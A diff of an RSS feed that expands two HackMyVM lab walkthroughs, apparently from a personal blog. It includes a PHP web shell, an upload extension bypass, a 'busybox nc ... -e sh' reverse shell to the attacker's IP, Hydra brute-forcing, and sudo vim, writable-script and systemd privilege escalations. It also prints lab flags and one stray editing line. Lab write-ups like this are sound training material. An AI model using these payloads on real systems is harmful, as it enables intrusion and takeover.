-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET POST OPTIONS HEAD
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Apache2 Debian Default Page: It works
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed: FTP on port &lt;strong&gt;21&lt;/strong&gt; and Apache HTTP on port &lt;strong&gt;80&lt;/strong&gt;. Since anonymous FTP access was enabled, it became the primary focus of enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Friendly machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.25</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through an anonymous FTP file upload, and escalate privileges by abusing a misconfigured sudo rule that allowed execution of Vim as root.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/friendly/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.25 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>21/tcp open  ftp     syn-ack ProFTPD
+</span></span><span style="display:flex;"><span>| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+</span></span><span style="display:flex;"><span>|_-rw-r--r--   1 root     root        10725 Feb 23  2023 index.html
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack Apache httpd 2.4.54 ((Debian))
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.54 (Debian)
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET POST OPTIONS HEAD
+</span></span><span style="display:flex;"><span>|_http-title: Apache2 Debian Default Page: It works
+</span></span></code></pre></div><p>Only two services were exposed: FTP on port <strong>21</strong> and Apache HTTP on port <strong>80</strong>. Since anonymous FTP access was enabled, it became the primary focus of enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="apache-http">Apache HTTP</h3>
+<p>Browsing to the web server displayed the default Apache page, indicating that no custom application was being served.</p>
+<p><img alt="Apache default page" loading="lazy" src="/images/hmv/friendly/http.png"></p>
+<hr>
+<h3 id="ftp-enumeration">FTP Enumeration</h3>
+<p>The Nmap scan revealed that anonymous FTP login was allowed and that an <code>index.html</code> file was available.</p>
+<p>After logging into the FTP server using the <code>anonymous</code> account, I downloaded the file.</p>
+<p><img alt="FTP index file" loading="lazy" src="/images/hmv/friendly/ftp_index.png"></p>
+<p>To verify whether this file was the same one being served by Apache, I also downloaded the webpage directly.</p>
+<p><img alt="Downloaded web page" loading="lazy" src="/images/hmv/friendly/wget_index.png"></p>
+<p>Comparing both files confirmed they were identical.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>diff index.html index.html.1
+</span></span></code></pre></div><p><img alt="File comparison" loading="lazy" src="/images/hmv/friendly/diff.png"></p>
+<p>This confirmed that the FTP directory mapped directly to the web root, meaning uploaded files would be accessible through the web server.</p>
+<hr>
+<h3 id="anonymous-ftp-file-upload">Anonymous FTP File Upload</h3>
+<p>Since anonymous users had write permissions, I uploaded the PentestMonkey PHP reverse shell to the FTP server.</p>
+<p>After testing, I removed unnecessary files to keep the FTP directory clean.</p>
+<p>To delete uploaded files through FTP:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mdelete &lt;filename&gt;
+</span></span></code></pre></div><p><img alt="Uploading reverse shell" loading="lazy" src="/images/hmv/friendly/upload_shell.png"></p>
+<p>Accessing the uploaded shell through the web server successfully triggered a reverse shell as the <code>www-data</code> user.</p>
+<p><img alt="Reverse shell" loading="lazy" src="/images/hmv/friendly/rev_shell.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>The initial foothold was obtained by uploading a PHP reverse shell through the anonymous FTP service and executing it via Apache.</p>
+<p>The shell was received as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>www-data
+</span></span></code></pre></div><hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--root">www-data → root</h3>
+<p>The first step was checking sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="Sudo permissions" loading="lazy" src="/images/hmv/friendly/sudo_perm.png"></p>
+<p>The <code>www-data</code> user was allowed to execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/vim
+</span></span></code></pre></div><p>as any user, including <strong>root</strong>, without supplying a password.</p>
+<p>This is a dangerous sudo misconfiguration because Vim allows execution of arbitrary shell commands.</p>
+<p>Using Vim, a root shell was obtained with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /usr/bin/vim -c <span style="color:#e6db74">&#39;:!/bin/bash&#39;</span>
+</span></span></code></pre></div><p><img alt="Privilege escalation" loading="lazy" src="/images/hmv/friendly/exp_vim.png"></p>
+<hr>
+<h3 id="locating-the-root-flag">Locating the Root Flag</h3>
+<p>Attempting to read <code>/root/root.txt</code> produced the following message:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Not yet! Find root.txt.
+</span></span></code></pre></div><p><img alt="Fake root flag" loading="lazy" src="/images/hmv/friendly/fake_root.png"></p>
+<p>Searching the filesystem located the actual flag.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name root.txt 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="Finding root flag" loading="lazy" src="/images/hmv/friendly/find_flag.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>No credentials were required.
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:b8cff8c9008e1c98a1f2937b4475acd6
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:66b5c58f3e83aff307441714d3e28d2f
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Immortal - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/immortal/</link>
       <pubDate>Fri, 10 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/immortal/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.20&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through an unrestricted file upload vulnerability, and escalate privileges by abusing writable Python code and a misconfigured &lt;code&gt;systemctl&lt;/code&gt; sudo rule.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/immortal/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;discovering-the-target&#34;&gt;Discovering the Target&lt;/h2&gt;
-&lt;p&gt;First, I identified the target IP address on the local network.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo arp-scan --interface vboxnet0 --localnet
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Output:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Interface: vboxnet0, type: EN10MB, MAC: 0a:00:27:00:00:00, IPv4: 10.10.10.2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;10.10.10.20     08:00:27:13:bb:b5       PCS Systemtechnik GmbH
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.20 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp open  ftp     vsftpd 3.0.3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.56
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The machine exposed only three services: FTP, SSH, and HTTP.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Immortal machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.20</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through an unrestricted file upload vulnerability, and escalate privileges by abusing writable Python code and a misconfigured <code>systemctl</code> sudo rule.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/immortal/vm.png"></p>
+<hr>
+<h2 id="discovering-the-target">Discovering the Target</h2>
+<p>First, I identified the target IP address on the local network.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo arp-scan --interface vboxnet0 --localnet
+</span></span></code></pre></div><p>Output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Interface: vboxnet0, type: EN10MB, MAC: 0a:00:27:00:00:00, IPv4: 10.10.10.2
+</span></span><span style="display:flex;"><span>10.10.10.20     08:00:27:13:bb:b5       PCS Systemtechnik GmbH
+</span></span></code></pre></div><hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.20 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>21/tcp open  ftp     vsftpd 3.0.3
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.56
+</span></span></code></pre></div><p>The machine exposed only three services: FTP, SSH, and HTTP.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="ftp-port-21">FTP (Port 21)</h3>
+<p>Anonymous login was enabled.</p>
+<p><img alt="FTP" loading="lazy" src="/images/hmv/immortal/ftp.png"></p>
+<p>A single file named <code>message.txt</code> was available.</p>
+<p><img alt="FTP message" loading="lazy" src="/images/hmv/immortal/ftp_message.png"></p>
+<p>The message itself was not useful, but it contained a username that could be useful for later enumeration:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>david
+</span></span></code></pre></div><hr>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>The web server was running Apache on port 80.</p>
+<p><img alt="HTTP" loading="lazy" src="/images/hmv/immortal/http.png"></p>
+<p>The website contained a simple password form. The application only required a password; there was no username field.</p>
+<p>To brute-force the password using Hydra, a username parameter was still required by the <code>http-post-form</code> module. I used the previously discovered username <code>david</code> as a placeholder, although it was not validated by the application.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hydra -l david -P ~/wordlists/rockyou.txt 10.10.10.20 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>http-post-form <span style="color:#e6db74">&#34;/index.php:password=^PASS^:Incorrect credentials&#34;</span> -V
+</span></span></code></pre></div><p>Hydra successfully discovered the password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>santiago
+</span></span></code></pre></div><p><img alt="Hydra success" loading="lazy" src="/images/hmv/immortal/hydra_suc.png"></p>
+<p>After entering the password on the website, additional directories became accessible:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>chat
+</span></span><span style="display:flex;"><span>important
+</span></span><span style="display:flex;"><span>tests
+</span></span></code></pre></div><p><img alt="Directory enumeration" loading="lazy" src="/images/hmv/immortal/dir_web.png"></p>
+<hr>
+<h3 id="file-upload-vulnerability">File Upload Vulnerability</h3>
+<p>Inside the <code>chat</code> directory, I found several files containing messages.</p>
+<p><img alt="Chat directory" loading="lazy" src="/images/hmv/immortal/chat.png"></p>
+<p>While reviewing the contents, one of the files referenced an interesting page:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>upload_an_incredible_message.php
+</span></span></code></pre></div><p><img alt="Chat messages" loading="lazy" src="/images/hmv/immortal/chat_messages.png"></p>
+<p>Opening this page revealed a file upload functionality.</p>
+<p><img alt="Upload page" loading="lazy" src="/images/hmv/immortal/weird_php.png"></p>
+<p>Since the application allowed users to upload files, I tested whether it properly restricted the uploaded file types.</p>
+<p>I first attempted to upload a simple PHP web shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">system</span>($_GET[<span style="color:#e6db74">&#39;cmd&#39;</span>]);
+</span></span><span style="display:flex;"><span><span style="color:#75715e">?&gt;</span><span style="color:#960050;background-color:#1e0010">
+</span></span></span></code></pre></div><p>The upload was rejected when using the <code>.php</code> extension.</p>
+<p>I then tested several alternative PHP extensions:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>.php    ❌
+</span></span><span style="display:flex;"><span>.php5   ❌
+</span></span><span style="display:flex;"><span>.phtml  ✅
+</span></span></code></pre></div><p>The <code>.phtml</code> extension was accepted, showing that the application was only validating the file extension. No header or MIME type modification was required.</p>
+<p><img alt="Successful upload" loading="lazy" src="/images/hmv/immortal/suc_upload.png"></p>
+<p>The uploaded shell was accessible from:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.20/longlife17/chat/
+</span></span></code></pre></div><p><img alt="Uploaded shell" loading="lazy" src="/images/hmv/immortal/found_file.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>After bypassing the upload restriction using the <code>.phtml</code> extension, I tested the uploaded shell to confirm remote command execution.</p>
+<p>Using <code>curl</code>, I executed a command through the uploaded file:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl <span style="color:#e6db74">&#34;http://10.10.10.20/longlife17/chat/&lt;uploaded_file&gt;.phtml?cmd=id&#34;</span>
+</span></span></code></pre></div><p>The command executed successfully, confirming code execution on the target.</p>
+<p>I then attempted to obtain a reverse shell. The traditional nc -e method did not work on the target system.</p>
+<p>Since BusyBox was available, I used its implementation of nc, which supports the -e option.</p>
+<p>Reverse shell payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>busybox nc 10.10.10.2 <span style="color:#ae81ff">9001</span> -e sh
+</span></span></code></pre></div><p><img alt="Payload" loading="lazy" src="/images/hmv/immortal/nc_payload.png"></p>
+<p>After starting a listener on my machine, the reverse shell was received successfully.</p>
+<p><img alt="Reverse shell" loading="lazy" src="/images/hmv/immortal/nc_shell.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--drake">www-data → drake</h3>
+<p>After getting a shell as <code>www-data</code>, I started enumerating the system for possible privilege escalation paths.</p>
+<p>The first thing I checked was sudo permissions:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>However, the command required a password, and the www-data account did not have one, so this path was not useful.</p>
+<p>I continued with manual enumeration of user directories to look for exposed files or credentials.</p>
+<p>The <code>david</code> home directory was inaccessible, but <code>drake</code>&rsquo;s home directory contained an unusual directory literally named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>...
+</span></span></code></pre></div><p><img alt="Weird directory" loading="lazy" src="/images/hmv/immortal/weird_dir.png"></p>
+<p>Inside it was a file named <code>pass.txt</code>.</p>
+<p><img alt="Passwords" loading="lazy" src="/images/hmv/immortal/passwds_drake.png"></p>
+<p>Contents:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>netflix : drake123
+</span></span><span style="display:flex;"><span>amazon : 123drake
+</span></span><span style="display:flex;"><span>shelldred : shell123dred (f4ns0nly)
+</span></span><span style="display:flex;"><span>system : kevcjnsgii
+</span></span><span style="display:flex;"><span>bank : myfavouritebank
+</span></span><span style="display:flex;"><span>nintendo : 123456
+</span></span></code></pre></div><p>The password stored for <code>system</code> successfully authenticated as <code>drake</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su drake
+</span></span></code></pre></div><p><img alt="Switch to drake" loading="lazy" src="/images/hmv/immortal/su_drake.png"></p>
+<hr>
+<h3 id="drake--eric">drake → eric</h3>
+<p>Checking sudo permissions revealed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><code>drake</code> was allowed to execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/opt/immortal.py
+</span></span></code></pre></div><p>as user <code>eric</code>.</p>
+<p>The Python script was writable by <code>drake</code>, making it possible to modify its contents.</p>
+<p>I replaced the script with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>os<span style="color:#f92672">.</span>system(<span style="color:#e6db74">&#34;bash&#34;</span>)
+</span></span></code></pre></div><p>Executing the allowed command spawned a shell as <code>eric</code>.</p>
+<p><img alt="Eric shell" loading="lazy" src="/images/hmv/immortal/su_eric.png"></p>
+<hr>
+<h3 id="eric--root">eric → root</h3>
+<p>While enumerating <code>eric</code>&rsquo;s home directory, nothing useful was found.</p>
+<p><img alt="Eric home" loading="lazy" src="/images/hmv/immortal/eric_home.png"></p>
+<p>However, <code>sudo -l</code> revealed that <code>eric</code> could manage the <code>immortal.service</code> systemd unit.</p>
+<p>Inspecting the service file revealed that it executed a command controlled by the service configuration.</p>
+<p><img alt="Service file" loading="lazy" src="/images/hmv/immortal/unit_file.png"></p>
+<p>Using <code>systemctl edit</code>, I modified the service to execute commands that copied <code>/bin/bash</code> to <code>/tmp</code> and assigned the SUID bit.</p>
+<p>After starting the modified service, the SUID shell provided root access.</p>
+<p><img alt="Systemd exploit" loading="lazy" src="/images/hmv/immortal/unit_exp.png"></p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/immortal/root_shell.png"></p>
+<p>You can make it playful while keeping the walkthrough style:</p>
+<h2 id="immortality-formula">Immortality Formula</h2>
+<p>After obtaining a root shell, I checked the contents of the root directory.</p>
+<p>Among the files, I found something that looked important:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>immortal_formula.txt
+</span></span></code></pre></div><p>Naturally, after taking over an &ldquo;immortal&rdquo; machine, the first thing to do was check the secret formula.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat immortal_formula.txt
+</span></span></code></pre></div><p>Output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>The formula for immortality is to live in someone else&#39;s mind.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Thank you very much for completing this machine, mortal person.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PD: Remember to eat healthy, drink plenty and sleep well.
+</span></span></code></pre></div><p>Sadly, no magic immortality formula was found. It was only a small message left by the author and had nothing to do with the exploitation path or privilege escalation.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Web:
+</span></span><span style="display:flex;"><span>password: santiago
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>drake:
+</span></span><span style="display:flex;"><span>password: kevcjnsgii
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:nothinglivesforever
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:fiNally1mMort4l
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
